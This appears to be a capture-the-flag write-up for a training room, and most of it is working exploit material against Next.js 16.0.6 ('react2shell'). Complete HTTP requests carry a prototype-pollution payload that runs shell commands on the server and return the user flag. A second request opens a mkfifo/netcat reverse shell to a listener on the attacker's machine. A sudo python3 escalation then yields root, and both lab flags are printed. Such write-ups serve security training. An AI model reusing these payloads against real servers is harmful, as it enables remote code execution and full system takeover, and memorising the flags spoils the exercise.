@@ -1,0 +1,134 @@
+Corp Website
+
+Valentine's Day is fast approaching, and "Romance & Co" are gearing up for their busiest season.
+
+Behind the scenes, however, things are going wrong. Security alerts suggest that "Romance & Co" has already been compromised. Logs are incomplete, developers defensive and Shareholders want answers now!
+
+As a security analyst, your mission is to retrace the attacker's, uncover how the attackers exploited the vulnerabilities found on the "Romance & Co" web application and determine exactly how the breach occurred.
+
+Address: http://10.64.158.157:3000
+
+========
+
+The web app uses Next.JS v16.0.6. The react2shell vulnerability has been fixed only since v16.0.7, thus the app should be vulnerable to it.
+
+In Burp suite, using the following request we get the user flag:
+
+POST / HTTP/1.1
+Host: 10.64.158.157:3000
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:147.0) Gecko/20100101 Firefox/147.0
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 740
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{
+  "then": "$1:__proto__:then",
+  "status": "resolved_model",
+  "reason": -1,
+  "value": "{\"then\":\"$B1337\"}",
+  "_response": {
+    "_prefix": "var res=process.mainModule.require('child_process').execSync('cat ~/user.txt',{'timeout':5000}).toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${res}`});",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+
+Response:
+
+HTTP/1.1 500 Internal Server Error
+Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding
+Cache-Control: no-cache, no-store, max-age=0, must-revalidate
+x-nextjs-cache: HIT
+x-nextjs-prerender: 1
+Content-Type: text/x-component
+Date: Sat, 14 Feb 2026 10:05:00 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Content-Length: 92
+
+0:{"a":"$@1","f":"","b":"3WpzTMYEK9QGOeqIBQxrR"}
+1:E{"digest":"THM{R34c7_2_5h311_3xpl017}"}
+
+THM{R34c7_2_5h311_3xpl017}
+--------
+
+Open a user-level reverse shell:
+
+nc -lvnp 4444
+
+This request opens it up:
+
+POST / HTTP/1.1
+Host: 10.64.158.157:3000
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:147.0) Gecko/20100101 Firefox/147.0
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 820
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{
+  "then": "$1:__proto__:then",
+  "status": "resolved_model",
+  "reason": -1,
+  "value": "{\"then\":\"$B1337\"}",
+  "_response": {
+    "_prefix": "var res=process.mainModule.require('child_process').execSync('rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 10.64.80.42 4444 >/tmp/f',{'timeout':5000}).toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${res}`});",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+
+
+/app $ sudo -l
+```
+Matching Defaults entries for daniel on romance:
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+Runas and Command-specific defaults for daniel:
+    Defaults!/usr/sbin/visudo env_keep+="SUDO_EDITOR EDITOR VISUAL"
+
+User daniel may run the following commands on romance:
+    (root) NOPASSWD: /usr/bin/python3
+```
+
+Well, since the user has root sudo for python3, let's use it.
+
+
+/app $ sudo python3 -c 'import os; os.execl("/bin/sh", "sh")'
+
+
+cat /root/root.txt
+
+
+THM{Pr1v_35c_47_175_f1n357}
